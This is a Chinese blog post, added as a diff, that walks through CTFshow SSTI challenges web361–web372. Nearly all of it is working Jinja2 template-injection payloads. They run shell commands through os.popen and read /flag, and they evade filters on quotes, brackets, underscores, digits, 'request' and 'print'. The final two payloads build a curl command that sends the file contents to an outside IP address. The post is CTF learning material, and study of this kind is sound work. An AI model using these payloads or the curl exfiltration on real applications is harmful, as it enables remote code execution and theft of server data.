@@ -1,0 +1,82 @@
+{
+  "title": "CTFshow SSTI",
+  "date": "2025-07-23T16:40:52+08:00",
+  "lastmod": "2025-07-23T16:40:53+08:00",
+  "draft": false,
+  "url": "/2025/07/23/ctfshow-ssti/",
+  "wordpress_id": 574,
+  "wordpress_source": "https://sun1028.top/2025/07/23/ctfshow-ssti/",
+  "description": "web361 简单测试一遍 ?name={{7*7}} 回显49证明存在SSTI，是jiaji 无过滤直接上p […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<h1 class="wp-block-heading">web361</h1>
+<p class="wp-block-paragraph">简单测试一遍</p>
+<pre class="wp-block-preformatted">?name=&#123;&#123;7*7}}</pre>
+<p class="wp-block-paragraph">回显49证明存在SSTI，是jiaji</p>
+<p class="wp-block-paragraph">无过滤直接上payload吧</p>
+<pre class="wp-block-preformatted">?name=&#123;&#123;[].__class__.__base__.__subclasses__()[132].__init__.__globals__["popen"]("cat /flag").read()}}</pre>
+<p class="wp-block-paragraph">多写几个payload</p>
+<pre class="wp-block-preformatted">?name=&#123;&#123;lipsum.__globals__["os"]["popen"]("cat /flag").read()}}<br/>​<br/>?name=&#123;&#123;url_for.__globals__["os"]["popen"]("cat /flag").read()}}<br/>​<br/>?name=&#123;&#123;lipsum.__globals__.__getitem__('os').popen('ls  /').read()}}</pre>
+<h1 class="wp-block-heading">web362</h1>
+<p class="wp-block-paragraph">用这俩可以秒掉</p>
+<pre class="wp-block-preformatted">&#123;&#123;url_for.__globals__["os"]["popen"]("cat /flag").read()}}<br/>&#123;&#123;lipsum.__globals__["os"]["popen"]("cat /flag").read()}}</pre>
+<p class="wp-block-paragraph">实际是过滤了数字</p>
+<p class="wp-block-paragraph">可以用全角bypass一下</p>
+<pre class="wp-block-preformatted">?name=&#123;&#123;().__class__.__mro__[-１].__subclasses__()[１３２].__init__.__globals__['popen']('cat /flag').read()}}</pre>
+<h1 class="wp-block-heading">web363</h1>
+<p class="wp-block-paragraph">过滤了单双引号</p>
+<p class="wp-block-paragraph">利用request</p>
+<pre class="wp-block-preformatted">?name=&#123;&#123;cycler.__init__.__globals__.os.popen(request.args.a).read()}}&amp;a=cat /flag<br/>​<br/>?name=&#123;&#123;url_for.__globals__[request.args.a][request.args.b](request.args.c).read()}}&amp;a=os&amp;b=popen&amp;c=cat /flag</pre>
+<h1 class="wp-block-heading">web364</h1>
+<p class="wp-block-paragraph">过滤了args，可以换其他的参数进行绕过，比如from，cookie和values等</p>
+<pre class="wp-block-preformatted">?name=&#123;&#123;url_for.__globals__[request.cookies.a][request.cookies.b](request.cookies.c).read()}}<br/>​<br/>Cookie:a=os;b=popen;c=cat /flag</pre>
+<h1 class="wp-block-heading">web365</h1>
+<p class="wp-block-paragraph">过滤了<code>[]</code>中括号args<code>""``''</code></p>
+<pre class="wp-block-preformatted">?name=&#123;&#123;url_for.__globals__.os.popen(request.cookies.a).read()}}<br/>Cookie:a=cat /flag<br/>​<br/>?name=&#123;&#123;lipsum.__globals__.os.popen(request.values.ocean).read()}}&amp;ocean=cat /flag</pre>
+<h1 class="wp-block-heading">web366</h1>
+<p class="wp-block-paragraph">过滤[],args ” ‘ _</p>
+<p class="wp-block-paragraph">利用attr过滤器</p>
+<pre class="wp-block-preformatted">?name=&#123;&#123;(lipsum|attr(request.values.a)).os.popen(request.values.b).read()}}&amp;a=__globals__&amp;b=cat%20/flag<br/>​<br/>?name=&#123;&#123;(lipsum|attr(request.cookies.a)).os.popen(request.cookies.b).read()}}<br/>a=__globals__;b=cat /flag</pre>
+<h1 class="wp-block-heading">web367</h1>
+<p class="wp-block-paragraph">过滤[],args ” ‘ _ os</p>
+<p class="wp-block-paragraph">多过滤了个os</p>
+<p class="wp-block-paragraph">加一个request就可以</p>
+<pre class="wp-block-preformatted">?name=&#123;&#123;(lipsum|attr(request.values.a)).get(request.values.b).popen(request.values.c).read()}}&amp;a=__globals__&amp;c=cat%20/flag&amp;b=os<br/>​<br/>?name=&#123;&#123;(lipsum|attr(request.cookies.a)).get(request.cookies.b).popen(request.cookies.c).read()}}<br/>Cookie:a=__globals__;b=os;c=cat /flag</pre>
+<h1 class="wp-block-heading">web368</h1>
+<p class="wp-block-paragraph">过滤[],args ” ‘ _ os &#123;&#123;</p>
+<p class="wp-block-paragraph">利用到{%%}</p>
+<pre class="wp-block-preformatted">?name={%print(123)%}</pre>
+<p class="wp-block-paragraph">回显123说明存在ssti</p>
+<pre class="wp-block-preformatted">?name={% print (lipsum|attr(request.values.a)).setdefault(request.values.b).popen(request.values.c).read() %}&amp;a=__globals__&amp;b=os&amp;c=cat /flag</pre>
+<p class="wp-block-paragraph">payload中这个setdefault()是因为我们要找的是globals出来的东西，是属于字典，要去获得其变量需要用中括号，但是中括号给过滤了，所以用此函数进行获取，也可以用get()函数</p>
+<pre class="wp-block-preformatted">?name={% print (lipsum|attr(request.values.a)).get(request.values.b).popen(request.values.c).read() %}&amp;a=__globals__&amp;b=os&amp;c=cat /flag</pre>
+<h1 class="wp-block-heading">web369</h1>
+<p class="wp-block-paragraph">过滤[],args ” ‘ _ os &#123;&#123; request</p>
+<p class="wp-block-paragraph">把request也给过滤了</p>
+<p class="wp-block-paragraph">用到jinja中的set语法</p>
+<p class="wp-block-paragraph"><strong>Jinja2 中的 <code>set</code></strong>：</p>
+<ul class="wp-block-list">
+<li>在 Jinja2 中，<code>set</code> 用来 <strong>定义</strong> 或 <strong>赋值</strong> 变量。它是 Jinja2 模板语言的一部分，不是 Python 的内建函数。通过 <code>set</code>，你可以在模板内创建变量，并为它们指定值。</li>
+<li>它的作用类似于 Python 中的 <code>=</code> 操作符，允许你在模板中使用变量。</li>
+<li><strong>语法</strong>：jinja<br/>{% set variable_name = value %}</li>
+</ul>
+<p class="wp-block-paragraph">还用到了python中的<code>dict()</code></p>
+<p class="wp-block-paragraph">其中join过滤器，他用于拼接，但是注意，他是拼接的键值</p>
+<pre class="wp-block-preformatted">?name=<br/>{% set po=dict(po=a,p=a)|join%}  //构造pop方法<br/>{% set a=(lipsum|string|list)|attr(po)(24)%} //用于获取_<br/>{% set ini=(a,a,dict(init=a)|join,a,a)|join()%} //获取__init__<br/>{% set glo=(a,a,dict(globals=a)|join,a,a)|join()%} //获取__globals__<br/>{% set geti=(a,a,dict(getitem=a)|join,a,a)|join()%} //获取__getitem__<br/>{% set built=(a,a,dict(builtins=a)|join,a,a)|join()%} //获取__builtins__<br/>{% set x=(q|attr(ini)|attr(glo)|attr(geti))(built)%} //拼接payload<br/>{% set chr=x.chr%}<br/>{% set file=chr(47)%2bchr(102)%2bchr(108)%2bchr(97)%2bchr(103)%} //利用chr构造flag<br/>{%print(x.open(file).read())%} //读取flag文件</pre>
+<h1 class="wp-block-heading">web370</h1>
+<p class="wp-block-paragraph">相比上一题多过滤了数字，可以用全角数字进行绕过</p>
+<pre class="wp-block-preformatted">?name=<br/>{% set po=dict(po=a,p=a)|join%}<br/>{% set a=(()|select|string|list)|attr(po)(２４)%}<br/>{% set ini=(a,a,dict(init=a)|join,a,a)|join()%}<br/>{% set glo=(a,a,dict(globals=a)|join,a,a)|join()%}<br/>{% set geti=(a,a,dict(getitem=a)|join,a,a)|join()%}<br/>{% set built=(a,a,dict(builtins=a)|join,a,a)|join()%}<br/>{% set x=(q|attr(ini)|attr(glo)|attr(geti))(built)%}<br/>{% set chr=x.chr%}<br/>{% set file=chr(４７)%2bchr(１０２)%2bchr(１０８)%2bchr(９７)%2bchr(１０３)%}<br/>{%print(x.open(file).read())%}</pre>
+<p class="wp-block-paragraph">也可多一步构造</p>
+<pre class="wp-block-preformatted">{%set a=dict(aaaa=b)|join|length%}{%print a%}<br/>回显4<br/>回显就是键名的长度</pre>
+<h1 class="wp-block-heading">web371</h1>
+<p class="wp-block-paragraph">print被ban了。利用反弹shell</p>
+<pre class="wp-block-preformatted">{%set zero=0%}<br/>{%set one=dict(c=a)|join|count%}<br/>{%set two=dict(cc=a)|join|count%}<br/>{%set three=dict(ccc=a)|join|count%}<br/>{%set four=dict(cccc=a)|join|count%}<br/>{%set five=dict(ccccc=a)|join|count%}<br/>{%set six=dict(cccccc=a)|join|count%}<br/>{%set seven=dict(ccccccc=a)|join|count%}<br/>{%set eight=dict(cccccccc=a)|join|count%}<br/>{%set nine=dict(ccccccccc=a)|join|count%}<br/>{%set pop=dict(pop=a)|join%}<br/>{%set kongge=(()|select|string|list)|attr(pop)(five*two)%}<br/>{%set xiahuaxian=(lipsum|string|list)|attr(pop)(three*eight)%}<br/>{%set maohao=(config|string|list)|attr(pop)(two*seven)%}<br/>{%set xiegang=(config|string|list)|attr(pop)(-eight*eight)%}<br/>{%set dian=(config|string|list)|attr(pop)(five*five*eight-nine)%}<br/>{%set globals=(xiahuaxian,xiahuaxian,dict(globals=a)|join,xiahuaxian,xiahuaxian)|join%}<br/>{%set get=dict(get=a)|join%}<br/>{%set builtins=(xiahuaxian,xiahuaxian,dict(builtins=a)|join,xiahuaxian,xiahuaxian)|join%}<br/>{%set open=(lipsum|attr(globals))|attr(get)(builtins)|attr(get)(dict(open=a)|join)%}<br/>{%set file=open((xiegang,dict(flag=a)|join)|join)|attr(dict(read=a)|join)()%}<br/>{%set command=(dict(curl=a)|join,kongge,dict(http=a)|join,maohao,xiegang,xiegang,three,nine,dian,one,zero,seven,dian,one,one,five,dian,one,nine,one,maohao,two,three,three,three,xiegang,file)|join%}<br/>{%set shell=(lipsum|attr(globals))|attr(get)(dict(o=a,s=b)|join)|attr(dict(popen=a)|join)(command)%}</pre>
+<p class="wp-block-paragraph">第二种方法可以利用curl外带数据</p>
+<h1 class="wp-block-heading">web372</h1>
+<p class="wp-block-paragraph">多加过滤了count，可以利用length替代</p>
+<pre class="wp-block-preformatted">?name={%set one=dict(c=a)|join|length%}<br/>{%set two=dict(cc=a)|join|length%}<br/>{%set three=dict(ccc=a)|join|length%}<br/>{%set four=dict(cccc=a)|join|length%}<br/>{%set five=dict(ccccc=a)|join|length%}<br/>{%set six=dict(cccccc=a)|join|length%}<br/>{%set seven=dict(ccccccc=a)|join|length%}<br/>{%set eight=dict(cccccccc=a)|join|length%}<br/>{%set nine=dict(ccccccccc=a)|join|length%}<br/>{%set pop=dict(pop=a)|join%}<br/>{%set kongge=(()|select|string|list)|attr(pop)(five*two)%}<br/>{%set xiahuaxian=(lipsum|string|list)|attr(pop)(three*eight)%}<br/>{%set maohao=(config|string|list)|attr(pop)(two*seven)%}<br/>{%set xiegang=(config|string|list)|attr(pop)(-eight*eight)%}<br/>{%set dian=(config|string|list)|attr(pop)(five*five*eight-nine)%}<br/>{%set globals=(xiahuaxian,xiahuaxian,dict(globals=a)|join,xiahuaxian,xiahuaxian)|join%}<br/>{%set get=dict(get=a)|join%}<br/>{%set builtins=(xiahuaxian,xiahuaxian,dict(builtins=a)|join,xiahuaxian,xiahuaxian)|join%}<br/>{%set open=(lipsum|attr(globals))|attr(get)(builtins)|attr(get)(dict(open=a)|join)%}<br/>{%set file=open((xiegang,dict(flag=a)|join)|join)|attr(dict(read=a)|join)()%}<br/>{%set command=(dict(curl=a)|join,kongge,dict(http=a)|join,maohao,xiegang,xiegang,three,nine,dian,one,zero,seven,dian,one,one,five,dian,one,nine,one,maohao,two,three,three,three,xiegang,file)|join%}<br/>{%set shell=(lipsum|attr(globals))|attr(get)(dict(o=a,s=b)|join)|attr(dict(popen=a)|join)(command)%}</pre>
+
